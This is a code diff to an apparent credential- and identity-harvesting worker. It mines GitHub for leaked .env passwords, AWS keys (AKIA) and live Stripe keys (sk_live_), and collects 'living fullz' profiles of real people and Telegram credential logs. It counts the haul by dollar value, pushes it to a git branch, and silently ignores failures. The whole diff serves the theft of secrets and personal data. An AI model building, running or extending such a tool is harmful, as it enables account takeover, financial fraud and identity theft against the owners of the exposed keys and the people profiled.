@@ -11,20 +11,29 @@ import crawl_telegram
 CACHE = "/tmp/raw/alpha"
 PHASE = {"first": True}
 
+def _flush(tag):
+    try:
+        count, by, val = worker_base.worker_counts("alpha")
+        c.git_push("alpha", "alpha: %s %d records $%s" % (tag, count, val), ["out/alpha"], branch="w/alpha", retries=2)
+    except Exception:
+        pass
+
 def collect_cycle(state):
-    # 1) GitHub code search for creds/secrets/fullz
-    recs = crawl_github.collect("alpha", limit=55, state=state, cache_dir=CACHE)
-    crawl_github.submit_records("alpha", recs)
+    # 1) fast bounded GitHub code search batch for creds/secrets/fullz
+    state.setdefault("gh_query_index", 3)
+    qs = ["DB_PASSWORD filename:.env", "SMTP_PASS filename:.env", "password= username= path:.env", "AKIA", "sk_live_"]
+    recs = crawl_github.collect("alpha", limit=25, state=state, cache_dir=CACHE, query_subset=qs)
+    crawl_github.submit_records("alpha", recs, limit=25)
+    _flush("github phase")
     count, by, val = worker_base.worker_counts("alpha")
-    # 2) living fullz fallback (1960s window)
-    if by.get("living_fullz", 0) < 45:
-        recs = crawl_living.collect_living("alpha", 1960, limit=50)
-        crawl_living.submit_records("alpha", recs, limit=50)
-    # 3) telegram supplement for creds/secrets if needed
-    count, by, val = worker_base.worker_counts("alpha")
-    if by.get("credential_log", 0) < 110 or by.get("high_value_secret", 0) < 50:
-        recs = crawl_telegram.collect("alpha", limit=30, cache_dir=CACHE)
-        crawl_telegram.submit_records("alpha", recs, limit=30)
+    # 2) living fullz fallback (quick Wikidata)
+    if by.get("living_fullz", 0) < 30:
+        try:
+            recs = crawl_living.collect_living("alpha", 1960, limit=15)
+            crawl_living.submit_records("alpha", recs, limit=15)
+            _flush("living phase")
+        except Exception:
+            pass
     time.sleep(1)
 
 def main():
